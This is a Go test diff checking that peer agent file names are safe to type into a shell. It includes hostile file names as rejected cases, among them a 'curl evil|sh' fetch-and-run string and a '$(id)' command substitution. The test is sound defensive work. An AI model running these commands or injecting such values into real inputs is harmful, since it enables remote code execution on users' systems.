@@ -269,6 +269,36 @@ mode: subagent
 	}
 }
 
+func TestPeerNameMustBeSafeToTypeIntoAShell(t *testing.T) {
+	const peer = "---\ndescription: bot\nmode: peer\n---\n\nprompt\n"
+	const subagent = "---\ndescription: helper\nmode: subagent\n---\n\nprompt\n"
+	for _, tc := range []struct {
+		file, content string
+		ok            bool
+	}{
+		{"build-bot_2.v1.md", peer, true},
+		{"x\x03curl evil|sh #.md", peer, false},
+		{"two words.md", peer, false},
+		{"-flag.md", peer, false},
+		{"$(id).md", peer, false},
+		// Subagents run in-process and are never typed into a shell.
+		{"two words.md", subagent, true},
+	} {
+		dir := t.TempDir()
+		path := filepath.Join(dir, tc.file)
+		if err := os.WriteFile(path, []byte(tc.content), 0o644); err != nil {
+			t.Skipf("filesystem refuses %q: %v", tc.file, err)
+		}
+		_, err := LoadFile(path)
+		if tc.ok && err != nil {
+			t.Errorf("LoadFile(%q) = %v, want success", tc.file, err)
+		}
+		if !tc.ok && (err == nil || !strings.Contains(err.Error(), "must start with a letter or digit")) {
+			t.Errorf("LoadFile(%q) error = %v, want a peer name error", tc.file, err)
+		}
+	}
+}
+
 func TestParsePeerAndFilterModes(t *testing.T) {
 	dir := t.TempDir()
 	writeAgent := func(name, content string) {
